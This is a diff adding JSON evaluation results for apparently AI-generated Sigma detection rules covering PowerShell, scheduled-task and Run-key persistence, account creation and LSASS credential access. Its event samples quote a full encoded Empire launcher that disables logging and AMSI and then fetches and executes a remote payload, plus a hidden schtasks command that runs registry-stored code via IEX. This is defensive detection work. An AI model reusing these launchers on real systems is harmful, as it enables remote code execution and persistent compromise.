@@ -1,0 +1,340 @@
+{
+  "created_at": "2026-12-26T12:31:42+00:00",
+  "source": "experiments/out/eval_v3.json rag_llm_repair",
+  "scenarios": {
+    "SC01": {
+      "rule_yaml": "title: SigmaForge AI - T1059.001 - SC01\nid: dff0de93-041a-5995-885a-8581ef1d4e25\nstatus: experimental\ndescription: Empire PowerShell launcher avec commande encodee base64\nlogsource:\n  category: process_creation\n  product: windows\ndetection:\n  selection:\n    Image|endswith:\n    - powershell.exe\n    - cmd.exe\n    CommandLine|contains:\n    - powershell\n    - cmd\n  condition: selection\ntags:\n- attack.t1059.001\nlevel: medium\n",
+      "tp_event_index": 1,
+      "fp_event_index": 117,
+      "tp_case": {
+        "matched": true,
+        "error": null,
+        "explanation": "selection.Image|endswith = \"*powershell.exe\"; selection.CommandLine|contains = \"*powershell*\"",
+        "clauses": [
+          {
+            "selection": "selection",
+            "field": "Image",
+            "modifiers": [
+              "endswith"
+            ],
+            "value": "\"*powershell.exe\"",
+            "clause": "selection.Image|endswith = \"*powershell.exe\""
+          },
+          {
+            "selection": "selection",
+            "field": "CommandLine",
+            "modifiers": [
+              "contains"
+            ],
+            "value": "\"*powershell*\"",
+            "clause": "selection.CommandLine|contains = \"*powershell*\""
+          }
+        ],
+        "counterfactuals": [
+          {
+            "field": "Image",
+            "original": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+            "replacement": "C:\\Windows\\System32\\whoami.exe",
+            "before": true,
+            "after": false,
+            "source_event_index": 7,
+            "source_label": "benign"
+          },
+          {
+            "field": "CommandLine",
+            "original": "\"C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe\" -noP -sta -w 1 -enc  SQBGACgAJABQAFMAVgBFAHIAcwBJAG8ATgBUAGEAQgBMAGUALgBQAFMAVgBFAFIAUwBJAE8AbgAuAE0AQQBKAG8AUgAgAC0ARwBlACAAMwApAHsAJAA1ADcAYQBmADAAPQBbAHIAZQBGAF0ALgBBAHMAUwBFAE0AQgBsAFkALgBHAEUAdABUAHkAUABlACgAJwBTAHkAcwB0AGUAbQAuAE0AYQBuAGEAZwBlAG0AZQBuAHQALgBBAHUAdABvAG0AYQB0AGkAbwBuAC4AVQB0AGkAbABzACcAKQAuACIARwBFAFQARgBJAGUAYABMAGQAIgAoACcAYwBhAGMAaABlAGQARwByAG8AdQBwAFAAbwBsAGkAYwB5AFMAZQB0AHQAaQBuAGcAcwAnACwAJwBOACcAKwAnAG8AbgBQAHUAYgBsAGkAYwAsAFMAdABhAHQAaQBjACcAKQA7AEkAZgAoACQANQA3AGEAZgAwACkAewAkADQAOABhAGMANgA9ACQANQA3AEEAZgAwAC4ARwBFAHQAVgBhAEwAdQBlACgAJABuAHUATABsACkAOwBJAGYAKAAkADQAOABBAGMANgBbACcAUwBjAHIAaQBwAHQAQgAnACsAJwBsAG8AYwBrAEwAbwBnAGcAaQBuAGcAJwBdACkAewAkADQAOABBAGMANgBbACcAUwBjAHIAaQBwAHQAQgAnACsAJwBsAG8AYwBrAEwAbwBnAGcAaQBuAGcAJwBdAFsAJwBFAG4AYQBiAGwAZQBTAGMAcgBpAHAAdABCACcAKwAnAGwAbwBjAGsATABvAGcAZwBpAG4AZwAnAF0APQAwADsAJAA0ADgAQQBjADYAWwAnAFMAYwByAGkAcAB0AEIAJwArACcAbABvAGMAawBMAG8AZwBnAGkAbgBnACcAXQBbACcARQBuAGEAYgBsAGUAUwBjAHIAaQBwAHQAQgBsAG8AYwBrAEkAbgB2AG8AYwBhAHQAaQBvAG4ATABvAGcAZwBpAG4AZwAnAF0APQAwAH0AJAB2AGEATAA9AFsAQwBvAGwATABFAEMAVABpAE8ATgBzAC4ARwBlAE4ARQByAGkAYwAuAEQAaQBjAFQAaQBPAG4AYQByAFkAWwBzAHQAUgBpAE4ARwAsAFMAWQBTAFQAZQBNAC4ATwBCAGoAZQBjAHQAXQBdADoAOgBuAEUAVwAoACkAOwAkAFYAQQBMAC4AQQBEAEQAKAAnAEUAbgBhAGIAbABlAFMAYwByAGkAcAB0AEIAJwArACcAbABvAGMAawBMAG8AZwBnAGkAbgBnACcALAAwACkAOwAkAHYAYQBMAC4AQQBkAGQAKAAnAEUAbgBhAGIAbABlAFMAYwByAGkAcAB0AEIAbABvAGMAawBJAG4AdgBvAGMAYQB0AGkAbwBuAEwAbwBnAGcAaQBuAGcAJwAsADAAKQA7ACQANAA4AEEAYwA2AFsAJwBIAEsARQBZAF8ATABPAEMAQQBMAF8ATQBBAEMASABJAE4ARQBcAFMAbwBmAHQAdwBhAHIAZQBcAFAAbwBsAGkAYwBpAGUAcwBcAE0AaQBjAHIAbwBzAG8AZgB0AFwAVwBpAG4AZABvAHcAcwBcAFAAbwB3AGUAcgBTAGgAZQBsAGwAXABTAGMAcgBpAHAAdABCACcAKwAnAGwAbwBjAGsATABvAGcAZwBpAG4AZwAnAF0APQAkAFYAQQBsAH0ARQBMAHMAZQB7AFsAUwBDAFIASQBwAHQAQgBsAE8AYwBLAF0ALgAiAEcAZQB0AEYAaQBlAGAATABkACIAKAAnAHMAaQBnAG4AYQB0AHUAcgBlAHMAJwAsACcATgAnACsAJwBvAG4AUAB1AGIAbABpAGMALABTAHQAYQB0AGkAYwAnACkALgBTAGUAdABWAEEATABVAEUAKAAkAE4AdQBsAEwALAAoAE4ARQBXAC0ATwBCAEoARQBDAFQAIABDAG8ATABsAGUAYwB0AEkATwBuAFMALgBHAEUATgBFAFIAaQBDAC4ASABBAHMAaABTAEUAdABbAFMAdAByAEkATgBHAF0AKQApAH0AJABSAEUAZgA9AFsAUgBFAGYAXQAuAEEAUwBzAGUAbQBCAGwAeQAuAEcAZQB0AFQAWQBQAEUAKAAnAFMAeQBzAHQAZQBtAC4ATQBhAG4AYQBnAGUAbQBlAG4AdAAuAEEAdQB0AG8AbQBhAHQAaQBvAG4ALgBBAG0AcwBpACcAKwAnAFUAdABpAGwAcwAnACkAOwAkAFIAZQBGAC4ARwBlAHQARgBJAGUATABEACgAJwBhAG0AcwBpAEkAbgBpAHQARgAnACsAJwBhAGkAbABlAGQAJwAsACcATgBvAG4AUAB1AGIAbABpAGMALABTAHQAYQB0AGkAYwAnACkALgBTAGUAVABWAEEAbAB1AGUAKAAkAG4AdQBMAGwALAAkAHQAcgBVAGUAKQA7AH0AOwBbAFMAWQBTAFQARQBNAC4ATgBlAFQALgBTAEUAUgB2AGkAYwBFAFAAbwBJAG4AVABNAEEAbgBBAGcARQBSAF0AOgA6AEUAWABQAEUAQwBUADEAMAAwAEMAbwBOAFQASQBuAHUARQA9ADAAOwAkAGEAOQA0ADgANgA9AE4AZQB3AC0ATwBiAEoARQBDAFQAIABTAHkAcwBUAEUAbQAuAE4ARQB0AC4AVwBlAGIAQwBsAEkARQBOAHQAOwAkAHUAPQAnAE0AbwB6AGkAbABsAGEALwA1AC4AMAAgACgAVwBpAG4AZABvAHcAcwAgAE4AVAAgADYALgAxADsAIABXAE8AVwA2ADQAOwAgAFQAcgBpAGQAZQBuAHQALwA3AC4AMAA7ACAAcgB2ADoAMQAxAC4AMAApACAAbABpAGsAZQAgAEcAZQBjAGsAbwAnADsAJABzAGUAcgA9ACQAKABbAFQARQB4AFQALgBFAG4AQwBPAGQAaQBuAGcAXQA6ADoAVQBOAEkAQwBvAGQARQAuAEcARQBUAFMAdAByAGkATgBHACgAWwBDAG8ATgBWAGUAUgB0AF0AOgA6AEYAUgBvAE0AQgBBAFMAZQA2ADQAUwB0AFIAaQBOAEcAKAAnAGEAQQBCADAAQQBIAFEAQQBjAEEAQQA2AEEAQwA4AEEATAB3AEEAeABBAEQAQQBBAEwAZwBBAHgAQQBEAEEAQQBMAGcAQQB4AEEARABBAEEATABnAEEAMQBBAEQAbwBBAE8AQQBBAHcAQQBBAD0APQAnACkAKQApADsAJAB0AD0AJwAvAGwAbwBnAGkAbgAvAHAAcgBvAGMAZQBzAHMALgBwAGgAcAAnADsAJABBADkANAA4ADYALgBIAGUAYQBkAEUAcgBzAC4AQQBEAGQAKAAnAFUAcwBlAHIALQBBAGcAZQBuAHQAJwAsACQAdQApADsAJABhADkANAA4ADYALgBQAFIATwBYAFkAPQBbAFMAeQBTAHQARQBtAC4ATgBlAFQALgBXAGUAYgBSAGUAUQB1AGUAcwB0AF0AOgA6AEQAZQBGAGEAVQBsAFQAVwBFAEIAUAByAE8AWABZADsAJABhADkANAA4ADYALgBQAFIATwBYAFkALgBDAFIAZQBkAEUATgB0AGkAYQBsAHMAIAA9ACAAWwBTAHkAUwBUAEUAbQAuAE4ARQB0AC4AQwByAGUARABFAE4AdABpAEEAbABDAGEAQwBIAGUAXQA6ADoARABFAGYAYQBVAEwAdABOAGUAdAB3AG8AUgBrAEMAUgBFAEQAZQBOAHQASQBBAGwAcwA7ACQAUwBjAHIAaQBwAHQAOgBQAHIAbwB4AHkAIAA9ACAAJABhADkANAA4ADYALgBQAHIAbwB4AHkAOwAkAEsAPQBbAFMAeQBzAFQARQBtAC4AVABlAFgAVAAuAEUAbgBDAG8ARABpAE4ARwBdADoAOgBBAFMAQwBJAEkALgBHAEUAVABCAFkAdABFAHMAKAAnADkAbABLAE0ATAAlAFQAQwAuAGoAbwA1AEgAQAA6AD8APgAwAG4AdQB2AFcAUwBlACoAYgBGAEkAfQBdAEUAQQAnACkAOwAkAFIAPQB7ACQARAAsACQASwA9ACQAQQByAEcAUwA7ACQAUwA9ADAALgAuADIANQA1ADsAMAAuAC4AMgA1ADUAfAAlAHsAJABKAD0AKAAkAEoAKwAkAFMAWwAkAF8AXQArACQASwBbACQAXwAlACQASwAuAEMAbwBVAE4AVABdACkAJQAyADUANgA7ACQAUwBbACQAXwBdACwAJABTAFsAJABKAF0APQAkAFMAWwAkAEoAXQAsACQAUwBbACQAXwBdAH0AOwAkAEQAfAAlAHsAJABJAD0AKAAkAEkAKwAxACkAJQAyADUANgA7ACQASAA9ACgAJABIACsAJABTAFsAJABJAF0AKQAlADIANQA2ADsAJABTAFsAJABJAF0ALAAkAFMAWwAkAEgAXQA9ACQAUwBbACQASABdACwAJABTAFsAJABJAF0AOwAkAF8ALQBiAFgAbwBSACQAUwBbACgAJABTAFsAJABJAF0AKwAkAFMAWwAkAEgAXQApACUAMgA1ADYAXQB9AH0AOwAkAEEAOQA0ADgANgAuAEgARQBBAEQAZQBSAHMALgBBAGQAZAAoACIAQwBvAG8AawBpAGUAIgAsACIASABDAHAATwBBAGMAbQBHAGQASQBPAEsAZwA9AGsAaABlAFQAegBZAGsAYgAyAFoATABJAEoAaQB0AGMANwBaAFgAbAA0AHgAeABzAHkAaABjAD0AIgApADsAJABkAGEAdABBAD0AJABhADkANAA4ADYALgBEAE8AdwBOAGwAbwBhAGQARABhAHQAQQAoACQAcwBlAFIAKwAkAFQAKQA7ACQASQB2AD0AJABEAEEAVABhAFsAMAAuAC4AMwBdADsAJABEAGEAVABhAD0AJABEAEEAVABhAFsANAAuAC4AJABkAGEAdABBAC4AbABFAG4ARwB0AGgAXQA7AC0AagBPAGkAbgBbAEMASABhAFIAWwBdAF0AKAAmACAAJABSACAAJABEAEEAdABhACAAKAAkAEkAVgArACQASwApACkAfABJAEUAWAA=",
+            "replacement": "taskhostw.exe Install $(Arg0)",
+            "before": true,
+            "after": false,
+            "source_event_index": 20,
+            "source_label": "benign"
+          }
+        ]
+      },
+      "fp_case": {
+        "matched": true,
+        "error": null,
+        "explanation": "selection.Image|endswith = \"*cmd.exe\"; selection.CommandLine|contains = \"*cmd*\"",
+        "clauses": [
+          {
+            "selection": "selection",
+            "field": "Image",
+            "modifiers": [
+              "endswith"
+            ],
+            "value": "\"*cmd.exe\"",
+            "clause": "selection.Image|endswith = \"*cmd.exe\""
+          },
+          {
+            "selection": "selection",
+            "field": "CommandLine",
+            "modifiers": [
+              "contains"
+            ],
+            "value": "\"*cmd*\"",
+            "clause": "selection.CommandLine|contains = \"*cmd*\""
+          }
+        ],
+        "counterfactuals": [
+          {
+            "field": "Image",
+            "original": "C:\\Windows\\System32\\cmd.exe",
+            "replacement": "C:\\Windows\\System32\\whoami.exe",
+            "before": true,
+            "after": false,
+            "source_event_index": 7,
+            "source_label": "benign"
+          },
+          {
+            "field": "CommandLine",
+            "original": "\"cmd\"",
+            "replacement": "taskhostw.exe Install $(Arg0)",
+            "before": true,
+            "after": false,
+            "source_event_index": 20,
+            "source_label": "benign"
+          }
+        ]
+      }
+    },
+    "SC02": {
+      "rule_yaml": "title: SigmaForge AI - T1053.005 - SC02\nid: 0f14e655-b364-5754-967a-77e09893cc15\nstatus: experimental\ndescription: Creation de tache planifiee de persistance via schtasks.exe\nlogsource:\n  category: process_creation\n  product: windows\ndetection:\n  selection:\n    Image|endswith: schtasks.exe\n    CommandLine|contains: schtasks\n  condition: selection\ntags:\n- attack.t1053.005\nlevel: medium\n",
+      "tp_event_index": 0,
+      "fp_event_index": 464,
+      "tp_case": {
+        "matched": true,
+        "error": null,
+        "explanation": "selection.Image|endswith = \"*schtasks.exe\"; selection.CommandLine|contains = \"*schtasks*\"",
+        "clauses": [
+          {
+            "selection": "selection",
+            "field": "Image",
+            "modifiers": [
+              "endswith"
+            ],
+            "value": "\"*schtasks.exe\"",
+            "clause": "selection.Image|endswith = \"*schtasks.exe\""
+          },
+          {
+            "selection": "selection",
+            "field": "CommandLine",
+            "modifiers": [
+              "contains"
+            ],
+            "value": "\"*schtasks*\"",
+            "clause": "selection.CommandLine|contains = \"*schtasks*\""
+          }
+        ],
+        "counterfactuals": [
+          {
+            "field": "Image",
+            "original": "C:\\Windows\\System32\\schtasks.exe",
+            "replacement": "C:\\Windows\\System32\\sc.exe",
+            "before": true,
+            "after": false,
+            "source_event_index": 645,
+            "source_label": "benign"
+          },
+          {
+            "field": "CommandLine",
+            "original": "\"C:\\windows\\system32\\schtasks.exe\" /Create /F /SC DAILY /ST 09:00 /TN MordorSchtask /TR \"C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe -NonI -W hidden -c \\\"IEX ([Text.Encoding]::UNICODE.GetString([Convert]::FromBase64String((gp HKCU:\\Software\\Microsoft\\Windows\\CurrentVersion debug).debug)))\\\"\"",
+            "replacement": "\"dwm.exe\"",
+            "before": true,
+            "after": false,
+            "source_event_index": 112,
+            "source_label": "benign"
+          }
+        ]
+      },
+      "fp_case": {
+        "matched": true,
+        "error": null,
+        "explanation": "selection.Image|endswith = \"*schtasks.exe\"; selection.CommandLine|contains = \"*schtasks*\"",
+        "clauses": [
+          {
+            "selection": "selection",
+            "field": "Image",
+            "modifiers": [
+              "endswith"
+            ],
+            "value": "\"*schtasks.exe\"",
+            "clause": "selection.Image|endswith = \"*schtasks.exe\""
+          },
+          {
+            "selection": "selection",
+            "field": "CommandLine",
+            "modifiers": [
+              "contains"
+            ],
+            "value": "\"*schtasks*\"",
+            "clause": "selection.CommandLine|contains = \"*schtasks*\""
+          }
+        ],
+        "counterfactuals": [
+          {
+            "field": "Image",
+            "original": "C:\\Windows\\System32\\schtasks.exe",
+            "replacement": "C:\\Windows\\System32\\sc.exe",
+            "before": true,
+            "after": false,
+            "source_event_index": 645,
+            "source_label": "benign"
+          },
+          {
+            "field": "CommandLine",
+            "original": "SCHTASKS  /Delete /TN spawn /F",
+            "replacement": "\"dwm.exe\"",
+            "before": true,
+            "after": false,
+            "source_event_index": 112,
+            "source_label": "benign"
+          }
+        ]
+      }
+    },
+    "SC03": {
+      "rule_yaml": "title: SigmaForge AI - T1547.001 - SC03\nid: 7829da61-87ba-5483-935b-c280554c06b2\nstatus: experimental\ndescription: Persistance par cle de registre Run CurrentVersion\nlogsource:\n  category: registry_set\n  product: windows\ndetection:\n  selection:\n    TargetObject|contains:\n    - HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run\n    - HKU\\S-1-5-21-3125456671-949036322-3048627137-1104\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\n    - HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\RunOnce\n    Image|startswith:\n    - C:\\Windows\\System32\\reg.exe\n    - C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe\n  condition: selection\ntags:\n- attack.t1547.001\nlevel: medium\n",
+      "tp_event_index": 2001,
+      "fp_event_index": null,
+      "tp_case": {
+        "matched": true,
+        "error": null,
+        "explanation": "selection.TargetObject|contains = \"*HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run*\"; selection.TargetObject|contains = \"*HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\RunOnce*\"; selection.Image|startswith = \"C:\\Windows\\System32\\reg.exe*\"",
+        "clauses": [
+          {
+            "selection": "selection",
+            "field": "TargetObject",
+            "modifiers": [
+              "contains"
+            ],
+            "value": "\"*HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run*\"",
+            "clause": "selection.TargetObject|contains = \"*HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run*\""
+          },
+          {
+            "selection": "selection",
+            "field": "TargetObject",
+            "modifiers": [
+              "contains"
+            ],
+            "value": "\"*HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\RunOnce*\"",
+            "clause": "selection.TargetObject|contains = \"*HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\RunOnce*\""
+          },
+          {
+            "selection": "selection",
+            "field": "Image",
+            "modifiers": [
+              "startswith"
+            ],
+            "value": "\"C:\\Windows\\System32\\reg.exe*\"",
+            "clause": "selection.Image|startswith = \"C:\\Windows\\System32\\reg.exe*\""
+          }
+        ],
+        "counterfactuals": [
+          {
+            "field": "TargetObject",
+            "original": "HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\RunOnceEx\\0001\\Depend\\1",
+            "replacement": "HKLM\\SOFTWARE\\BlackLivesMatter\\Ed7",
+            "before": true,
+            "after": false,
+            "source_event_index": 2008,
+            "source_label": "benign"
+          },
+          {
+            "field": "Image",
+            "original": "C:\\Windows\\system32\\reg.exe",
+            "replacement": "System",
+            "before": true,
+            "after": false,
+            "source_event_index": 450,
+            "source_label": "benign"
+          }
+        ]
+      }
+    },
+    "SC04": {
+      "rule_yaml": "title: SigmaForge AI - T1136.001 - SC04\nid: 21dc1d26-f681-557c-800f-01c6c5e2401c\nstatus: experimental\ndescription: Creation de compte local Windows (T1136.001)\nlogsource:\n  product: windows\n  service: security\ndetection:\n  selection:\n    EventID: 4720\n    Channel: Security\n  condition: selection\ntags:\n- attack.t1136.001\nlevel: medium\n",
+      "tp_event_index": 1371,
+      "fp_event_index": null,
+      "tp_case": {
+        "matched": true,
+        "error": null,
+        "explanation": "selection.EventID = 4720; selection.Channel = \"Security\"",
+        "clauses": [
+          {
+            "selection": "selection",
+            "field": "EventID",
+            "modifiers": [],
+            "value": "4720",
+            "clause": "selection.EventID = 4720"
+          },
+          {
+            "selection": "selection",
+            "field": "Channel",
+            "modifiers": [],
+            "value": "\"Security\"",
+            "clause": "selection.Channel = \"Security\""
+          }
+        ],
+        "counterfactuals": [
+          {
+            "field": "EventID",
+            "original": 4720,
+            "replacement": 4690,
+            "before": true,
+            "after": false,
+            "source_event_index": 7,
+            "source_label": "benign"
+          }
+        ]
+      }
+    },
+    "SC05": {
+      "rule_yaml": "title: SigmaForge AI - T1003.001 - SC05\nid: 502ab549-14f8-570f-8e73-e391686ce51b\nstatus: experimental\ndescription: Acces memoire au processus LSASS (credential dumping)\nlogsource:\n  category: process_access\n  product: windows\ndetection:\n  selection:\n    TargetImage|endswith: lsass.exe\n    GrantedAccess:\n    - '0x1438'\n    - '0x1fffff'\n  condition: selection\ntags:\n- attack.t1003.001\nlevel: medium\n",
+      "tp_event_index": 320,
+      "fp_event_index": null,
+      "tp_case": {
+        "matched": true,
+        "error": null,
+        "explanation": "selection.TargetImage|endswith = \"*lsass.exe\"; selection.GrantedAccess = \"0x1fffff\"",
+        "clauses": [
+          {
+            "selection": "selection",
+            "field": "TargetImage",
+            "modifiers": [
+              "endswith"
+            ],
+            "value": "\"*lsass.exe\"",
+            "clause": "selection.TargetImage|endswith = \"*lsass.exe\""
+          },
+          {
+            "selection": "selection",
+            "field": "GrantedAccess",
+            "modifiers": [],
+            "value": "\"0x1fffff\"",
+            "clause": "selection.GrantedAccess = \"0x1fffff\""
+          }
+        ],
+        "counterfactuals": [
+          {
+            "field": "TargetImage",
+            "original": "C:\\Windows\\system32\\lsass.exe",
+            "replacement": "C:\\Windows\\Explorer.EXE",
+            "before": true,
+            "after": false,
+            "source_event_index": 69,
+            "source_label": "benign"
+          },
+          {
+            "field": "GrantedAccess",
+            "original": "0x1fffff",
+            "replacement": "0x40",
+            "before": true,
+            "after": false,
+            "source_event_index": 88,
+            "source_label": "benign"
+          }
+        ]
+      }
+    }
+  }
+}
